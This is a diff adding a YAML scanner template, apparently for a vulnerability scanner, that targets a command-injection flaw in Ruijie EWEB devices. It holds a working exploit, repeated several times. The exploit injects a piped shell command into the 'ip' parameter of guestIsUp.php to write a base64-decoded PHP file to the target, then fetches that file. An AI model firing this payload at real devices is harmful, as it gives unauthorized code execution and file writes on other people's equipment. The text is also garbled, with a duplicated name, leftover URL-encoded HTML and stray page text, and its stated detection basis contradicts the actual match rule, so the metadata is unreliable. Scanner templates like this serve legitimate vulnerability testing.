@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-13441'
+Name: 'poc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/guest_auth/guestIsUp.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+      Content-Type: application/x-www-form-urlencoded
+    AdditionalParams: |-
+      $r1 = randAlpha(4)
+      $r2 = randAlpha(4)
+      $phpcode = "<?php echo '$r1'; unlink(__FILE__); ?>"
+      $payload = base64($phpcode)
+    PostData: |-
+      ip=127.0.0.1|echo '$payload' | base64 -d > $r2.php&mac=00-00
+    Remark: '第一步：guestIsUp.php 参数注入写 webshell（base64 解码落盘 $r2.php，语料原版口径）'
+  - Method: GET
+    Url: '/guest_auth/$r2.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '第二步：访问落盘 webshell，回显 $r1 即判定'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: $r1
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】poc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650
+  
+  【复现要点（语料节选）】
+  %3Cbr%3Epoc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650%3Cbr%3E%3Cbr%3E请输入需要翻译的内容。%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Ename: poc-yaml-ruijie-eweb-rce-cnvd-2021-09650
+  manual: true
+  transport: http
+  set:
+   r1: randomLowercase(4)
+   r2: randomLowercase(4)
+   phpcode: %3E
+   "%3C?php echo '" + r1 + "'; unlink(__FILE__); ?%3E"
+   payload: base64(phpcode)
+  rules:
+   r0:
+   request:
+   cache: true
+   method: POST
+   path: /guest_auth/guestIsUp.php
+   body: |
+   ip=127.0.0.1|echo '{{payload}}' | base64 -d %3E {{r2}}.php&mac=00-00
+   expression: response.status == 200
+   r1:
+   request:
+   cache: true
+   method: GET
+   path: /guest_auth/{{r2}}.php
+   expression: response.status == 200 && response.body.bcontains(bytes(r1))
+  expression: r0() && r1()
+  detail:
+   author: White(https://github.com/WhiteHSBG)
+   links:
+   - https://xz.aliyun.com/t/9016?page=1
+   - https://www.ruijie.com.cn/gy/xw-aqtg-gw/86747/
+  %3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20241126/ruijie-eweb-rce-cnvd-2021-09650.yaml|" title="ruijie-eweb-rce
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-26165）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126165
+  https://github.com/WhiteHSBG
+  https://xz.aliyun.com/t/9016?page=1
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: poc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650
+    Description: |
+      【语料描述】poc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650
+      
+      【复现要点（语料节选）】
+      %3Cbr%3Epoc-yaml-ruijie-eweb-rce-cnVD-2021-09650poc-yaml-ruijie-eweb-rce-cnvd-2021-09650%3Cbr%3E%3Cbr%3E请输入需要翻译的内容。%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Ename: poc-yaml-ruijie-eweb-rce-cnvd-2021-09650
+      manual: true
+      transport: http
+      set:
+       r1: randomLowercase(4)
+       r2: randomLowercase(4)
+       phpcode: %3E
+       "%3C?php echo '" + r1 + "'; unlink(__FILE__); ?%3E"
+       payload: base64(phpcode)
+      rules:
+       r0:
+       request:
+       cache: true
+       method: POST
+       path: /guest_auth/guestIsUp.php
+       body: |
+       ip=127.0.0.1|echo '{{payload}}' | base64 -d %3E {{r2}}.php&mac=00-00
+       expression: response.status == 200
+       r1:
+       request:
+       cache: true
+       method: GET
+       path: /guest_auth/{{r2}}.php
+       expression: response.status == 200 && response.body.bcontains(bytes(r1))
+      expression: r0() && r1()
+      detail:
+       author: White(https://github.com/WhiteHSBG)
+       links:
+       - https://xz.aliyun.com/t/9016?page=1
+       - https://www.ruijie.com.cn/gy/xw-aqtg-gw/86747/
+      %3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20241126/ruijie-eweb-rce-cnvd-2021-09650.yaml|" title="ruijie-eweb-rce
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-26165）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-26165)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-26165). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
